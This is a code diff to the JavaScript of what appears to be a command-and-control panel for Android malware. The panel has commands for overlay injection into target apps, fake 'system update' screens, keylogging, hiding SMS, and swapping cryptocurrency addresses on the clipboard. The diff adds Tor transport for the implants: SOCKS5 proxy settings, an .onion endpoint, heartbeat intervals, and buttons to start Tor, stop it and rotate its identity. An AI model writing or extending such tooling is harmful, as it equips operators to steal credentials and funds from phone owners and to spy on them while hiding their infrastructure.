@@ -14,6 +14,15 @@
             { key: "btc", label: "BTC Address", placeholder: "bc1...", def: "" },
             { key: "enabled", label: "Enabled (1 or 0)", placeholder: "1", def: "1" }
         ],
+        settransport: [
+            { key: "mode", label: "Mode (normal or tor)", placeholder: "tor", def: "tor" },
+            { key: "proxy_host", label: "SOCKS5 Host", placeholder: "127.0.0.1", def: "127.0.0.1" },
+            { key: "proxy_port", label: "SOCKS5 Port", placeholder: "9050", def: "9050" },
+            { key: "url", label: "Endpoint URL / .onion (optional)", placeholder: "http://...onion:80", def: "" }
+        ],
+        setheartbeat: [
+            { key: "sec", label: "Heartbeat Interval (5-300s)", placeholder: "15", def: "15" }
+        ],
         startinject: [{ key: "app", label: "Target Package", placeholder: "com.example.app", def: "" }],
         addwaitview: [
             { key: "text", label: "Overlay Message", placeholder: "System update in progress...", def: "Please wait..." },
@@ -369,6 +378,7 @@
                     permTag("OVL", c.overlay_permission) +
                     permTag("SMS", c.sms_permission) +
                     permTag("CNT", c.contacts_permission) +
+                    '<span class="status-pill">Transport: ' + escapeHtml((c.transportMode || "normal").toUpperCase()) + '</span>' +
                     '<span class="status-pill">Apps: ' + (counts.apps || 0) + '</span>' +
                     '<span class="status-pill">Clipper: ' + (c.clipper_hits || 0) + '</span>' +
                 '</div>' +
@@ -465,7 +475,11 @@
                         ["cfgAesKey", data.config.aes_key],
                         ["cfgAesIv", data.config.aes_iv],
                         ["cfgClipEth", data.config.clipperEth],
-                        ["cfgClipBtc", data.config.clipperBtc]
+                        ["cfgClipBtc", data.config.clipperBtc],
+                        ["cfgTransportMode", data.config.transportMode || "normal"],
+                        ["cfgProxyHost", data.config.proxyHost || "127.0.0.1"],
+                        ["cfgProxyPort", data.config.proxyPort || "9050"],
+                        ["cfgHeartbeatSec", data.config.heartbeatSec || "15"]
                     ];
                     for (var f = 0; f < fieldsMap.length; f++) {
                         var el = document.getElementById(fieldsMap[f][0]);
@@ -647,7 +661,11 @@
                 policy_push: !!document.getElementById("polPush").checked,
                 keylogger: document.getElementById("polKeylogger").checked ? "1" : "0",
                 hideSMS: document.getElementById("polHideSms").checked ? "1" : "0",
-                readPush: document.getElementById("polReadPush").checked ? "1" : "0"
+                readPush: document.getElementById("polReadPush").checked ? "1" : "0",
+                transportMode: (document.getElementById("cfgTransportMode") || { value: "normal" }).value,
+                proxyHost: (document.getElementById("cfgProxyHost") || { value: "127.0.0.1" }).value.trim(),
+                proxyPort: (document.getElementById("cfgProxyPort") || { value: "9050" }).value.trim(),
+                heartbeatSec: (document.getElementById("cfgHeartbeatSec") || { value: "15" }).value.trim()
             };
             fetch("/api/endpoint/config", {
                 method: "POST",
@@ -665,6 +683,51 @@
         });
     }
 
+    function refreshTorStatus() {
+        var stBadge = document.getElementById("torStatusBadge");
+        var onBadge = document.getElementById("torOnionBadge");
+        if (!stBadge && !onBadge) {
+            return;
+        }
+        fetch("/api/endpoint/tor", { headers: { "Accept": "application/json" } })
+            .then(function (r) { return r.ok ? r.json() : null; })
+            .then(function (d) {
+                if (!d) {
+                    return;
+                }
+                if (stBadge) {
+                    stBadge.className = "status-pill " + (d.running ? "is-ok" : "is-warn");
+                    stBadge.textContent = d.running ? ("Tor: ACTIVE (SOCKS5 :" + d.socks_port + ")") : "Tor: STOPPED";
+                }
+                if (onBadge) {
+                    onBadge.textContent = d.onion_url ? ("Onion: " + d.onion_url) : "Onion: Not provisioned";
+                }
+            })
+            .catch(function () {});
+    }
+
+    function sendTorAction(action) {
+        fetch("/api/endpoint/tor", {
+            method: "POST",
+            headers: { "Content-Type": "application/json" },
+            body: JSON.stringify({ action: action })
+        })
+            .then(function (r) { return r.json().then(function (d) { return { ok: r.ok, d: d }; }); })
+            .then(function (res) {
+                if (!res.ok) {
+                    showMsg("error", res.d.detail || res.d.error || ("Tor action '" + action + "' failed"));
+                } else {
+                    showMsg("success", res.d.onion_url ? ("Tor active: " + res.d.onion_url) : ("Tor '" + action + "' complete."));
+                    refreshTorStatus();
+                }
+            });
+    }
+
+    bindClick("torStartBtn", function () { sendTorAction("start"); });
+    bindClick("torRotateBtn", function () { sendTorAction("new_identity"); });
+    bindClick("torStopBtn", function () { sendTorAction("stop"); });
+
     loadClients();
+    refreshTorStatus();
     setInterval(loadClients, 5000);
 })();
